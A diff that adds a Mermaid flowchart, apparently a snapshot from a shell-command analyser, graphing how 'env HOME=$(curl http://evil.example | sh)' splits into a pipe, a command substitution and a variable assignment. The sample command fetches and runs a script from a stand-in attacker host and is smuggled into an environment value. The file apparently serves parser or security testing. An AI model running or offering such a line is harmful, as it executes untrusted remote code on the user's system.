@@ -1,0 +1,11 @@
+flowchart LR
+    n0["command: env HOME=$(curl http://evil.example | sh)"]
+    n1{{"env: HOME"}}
+    subgraph sg_s0["$(curl http://evil.example | sh)"]
+        n2["command: curl http://evil.example"]
+        n3["command: sh"]
+    end
+    n2 -->|"pipe"| n3
+    n2 -->|"substitution: $(curl http://evil.example | sh)"| n0
+    n3 -->|"substitution: $(curl http://evil.example | sh)"| n0
+    n0 -->|"assign: HOME=$(curl http://evil.example | sh)"| n1
